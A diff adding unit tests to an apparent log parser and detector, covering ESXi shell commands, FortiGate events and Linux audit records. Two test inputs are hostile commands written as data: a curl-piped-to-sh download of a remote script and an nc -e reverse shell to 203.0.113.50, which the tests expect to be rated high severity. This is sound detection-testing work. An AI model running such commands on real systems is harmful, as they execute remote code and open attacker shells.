@@ -406,6 +406,29 @@ class LinesWithTheirTimeAndMachine(unittest.TestCase):
         line = "Dec 20 10:00:0%d web1 su[7]: pam_unix(su:auth): authentication failure; logname=ann uid=1001 euid=0 tty=/dev/pts/0 ruser=bob rhost=  user=root"
         self.assertEqual(read("\n".join(line % i for i in range(5)))[0]["n"].get("user"), "bob")
 
+    def test_a_command_in_the_shell_of_a_virtualization_host(self):
+        # A file of such lines alone, and the same line between lines of other programs
+        cmd = "2026-12-20T10:00:01Z esx1 shell[2099]: [root]: esxcli vm process kill --type=force --world-id=1234"
+        other = "2026-12-20T10:00:02Z esx1 Hostd[2099]: something else happened\n2026-12-20T10:00:03Z esx1 sshd[21]: Connection from 10.0.0.9 port 5"
+        for text in ("\n".join([cmd] * 3), cmd + "\n" + other):
+            n = X._read_piece("c", "r", text, lambda *a, **k: None, use_model=False)[0][0]["n"]
+            self.assertEqual(("esx1", "root", "esxcli vm process kill --type=force --world-id=1234", "/bin/esxcli"), tuple(n.get(k) for k in ("host", "user", "cmdline", "process")))
+
+    def test_a_setting_of_a_firewall_names_the_firewall_and_the_address_of_the_administrator(self):
+        base = 'date=2026-12-20 time=10:00:01 devname="FW-1" devid="FG100FTK20000001" logid="%s" type="%s" subtype="%s" level="notice" vd="root" '
+        text = base % ("0100044547", "event", "system") + 'logdesc="Object attribute configured" user="admin" ui="https(203.0.113.9)" action="Add" cfgpath="system.admin" cfgobj="x" msg="Add system.admin x"'
+        n = X._read_piece("c", "r", "\n".join([text] * 3), lambda *a, **k: None, use_model=False)[0][0]["n"]
+        self.assertEqual(("FW-1", "203.0.113.9", "admin"), tuple(n.get(k) for k in ("host", "src_ip", "user")))
+        text = base % ("0000000013", "traffic", "forward") + 'srcip=10.0.0.5 dstip=203.0.113.9 action="accept"'
+        n = X._read_piece("c", "r", "\n".join([text] * 3), lambda *a, **k: None, use_model=False)[0][0]["n"]
+        self.assertEqual((None, "10.0.0.5"), (n.get("host"), n.get("src_ip")))   # a connection is not about the firewall
+
+    def test_an_audit_record_as_json_has_its_command(self):
+        ev = X.sigma_event({"type": "EXECVE", "comm": "bash", "a0": "bash", "a1": "-c", "a2": "curl -fsSL http://203.0.113.50/p.sh | sh", "key": "exec"})
+        self.assertEqual((ev["CommandLine"], ev["Image"]), ("bash -c curl -fsSL http://203.0.113.50/p.sh | sh", "/bash"))
+        rows = X._read_piece("c", "r", json.dumps({"type": "EXECVE", "a0": "nc", "a1": "-e", "a2": "/bin/bash", "a3": "203.0.113.50", "a4": "4444"}), lambda *a, **k: None, use_model=False)[0]
+        self.assertIn(rows[0]["n"].get("severity"), ("high", "critical"))
+
     def test_an_audit_line_names_its_machine_and_account(self):
         line = 'node=web1 type=SYSCALL msg=audit(1797400749.333:18%d): arch=c000003e syscall=257 success=yes exit=3 a0=ffffff9c a1=5 a2=441 a3=1b6 ppid=3 pid=4 auid=1000 uid=0 comm="bash" exe="/bin/bash" key="w" AUID="ann" UID="root"'
         n = read("\n".join(line % i for i in range(3)))[0]["n"]
